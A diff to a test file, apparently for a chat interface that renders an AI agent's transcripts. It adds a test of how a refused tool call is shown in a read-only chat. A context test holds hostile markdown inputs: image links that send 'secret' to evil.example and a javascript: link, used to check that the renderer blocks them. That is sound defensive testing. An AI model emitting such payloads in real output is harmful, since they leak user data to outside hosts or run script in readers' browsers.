@@ -129,6 +129,13 @@ it('groups events and keeps only the newest chat', () => {
   expect(items[2].text).toBe('ab');
 });
 
+it('says how to allow edits when a read-only chat refuses one', () => {
+  const refusal = [{ n: 1, type: 'start' }, { n: 2, type: 'tool', id: 'a', title: 'Approve Plan', status: 'pending' }, { n: 3, type: 'note', text: 'Refused: Approve Plan (read-only)' }];
+  const items = transcript([...refusal, { n: 4, type: 'tool', id: 'a', title: 'Approve Plan', status: 'failed' }, { n: 5, type: 'done', reason: 'cancelled' }]);
+  expect(items.map((i) => i.type)).toEqual(['tools', 'note']); // no "Stopped." that nobody asked for
+  expect(items[1].text).toContain('Allow edits');
+});
+
 it('does not load images or run HTML from a model', () => {
   const { container } = render(<Markdown>{'![x](https://evil.example/?q=secret) <img src="https://evil.example/2"> [go](javascript:alert(1)) [ok](https://github.com)'}</Markdown>);
   expect(container.querySelector('img')).toBeNull();
